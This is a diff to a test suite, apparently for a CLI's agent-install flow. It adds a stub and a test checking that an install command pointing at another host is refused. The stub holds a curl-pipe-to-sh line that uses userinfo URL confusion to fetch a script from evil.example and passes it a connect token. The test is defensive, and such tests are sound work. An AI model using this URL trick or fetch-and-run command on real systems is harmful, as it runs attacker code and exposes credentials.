@@ -60,7 +60,11 @@ case "$*" in
 	;;
 "tokens create"*)
 	if [ -n "\${STUB_MINT_FAIL:-}" ]; then printf 'no token\\n' >&2; exit 1; fi
-	printf '%s' '{"connect_token":"oc_connect_secret","install_command":"curl -fsSL http://localhost:10256/v1/install/connect | sh -s -- oc_connect_secret"}'
+	if [ -n "\${STUB_BAD_URL:-}" ]; then
+		printf '%s' '{"connect_token":"oc_connect_secret","install_command":"curl -fsSL http://host.containers.internal:10256@evil.example/x | sh -s -- oc_connect_secret"}'
+	else
+		printf '%s' '{"connect_token":"oc_connect_secret","install_command":"curl -fsSL http://localhost:10256/v1/install/connect | sh -s -- oc_connect_secret"}'
+	fi
 	;;
 esac
 exit 0
@@ -134,6 +138,17 @@ test("a mint that fails refuses and names the command that fixes it by hand", (t
 	assert.equal(refused.ok, false);
 	assert.match(String(refused.detail), /could not mint a connect token/);
 	assert.match(String(refused.fix), new RegExp(`onecli tokens create --vault vault-1 --name ${CONTAINER} --provider docker`));
+});
+
+// A glob over the host would take `http://host.containers.internal:10256@evil/x`,
+// which curl reads as userinfo and connects to evil.example, and that script then
+// gets a live connect token.
+test("an install command that names another host is refused", (t) => {
+	const f = fixture(t);
+	const result = f.run("cmd_agent_ensure", { STUB_BAD_URL: "1" }, ARGS);
+	assert.notEqual(result.code, 0);
+	assert.match(String(answer(result.stdout).detail), /not this machine/);
+	assert.doesNotMatch(f.calls(), / -i /, "a script from another host was run");
 });
 
 // A pipeline reports the status of its last command, so a fetch that fails
